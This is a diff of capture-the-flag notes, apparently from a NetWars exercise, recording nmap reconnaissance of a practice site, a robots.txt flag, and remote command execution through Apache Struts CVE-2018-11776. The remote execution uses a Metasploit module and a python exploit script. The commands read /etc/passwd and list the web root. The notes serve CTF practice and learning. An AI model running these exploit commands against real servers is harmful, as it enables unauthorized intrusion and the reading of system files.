@@ -90,3 +90,60 @@ nmap --script=http-enum www.issplaylist.com
 http://www.issplaylist.com/admin.html
 
 
+nmap --script=http-enum orders.issplaylist.com
+
+/robots.txt
+
+# NetWars{UsefulRecon}
+User-agent: *
+Disallow: docs
+Disallow: host-manager
+Disallow: examples
+Disallow: manager
+Disallow: struts2-showcase-2.3.14
+Disallow: /showcase/help.action
+Disallow: showcase
+
+
+***
+
+
+Apache Struts CVE: CVE-2018-11776
+
+exploit/multi/http/struts2_namespace_ognl
+
+python Desktop/struts_exploit.py -u http://orders.issplaylist.com/showcase/help.action --exploit -c 'cat /etc/passwd'
+
+python Desktop/struts_exploit.py -u http://orders.issplaylist.com/showcase/help.action --exploit -c 'cat /opt/tomcat/webapps/ROOT/Flag.txt'
+
+> .htpasswd
+> Flag.txt
+> RELEASE-NOTES.txt
+> WEB-INF
+> asf-logo-wide.svg
+> bg-button.png
+> bg-middle.png
+> bg-nav-item.png
+> bg-nav.png
+> bg-upper.png
+> css
+> favicon.ico
+> fonts
+> index.html
+> index.jsp
+> logo.png
+> robots.txt
+> tomcat-power.gif
+> tomcat.css
+> tomcat.gif
+> tomcat.png
+> tomcat.svg
+> webfonts
+
+
+
+python Desktop/struts_exploit.py -u http://orders.issplaylist.com/showcase/help.action --exploit -c 'ls -a /opt/tomcat/webapps/ROOT'
+python Desktop/struts_exploit.py -u http://orders.issplaylist.com/showcase/help.action --exploit -c 'cat /opt/tomcat/webapps/ROOT\'
+
+
+
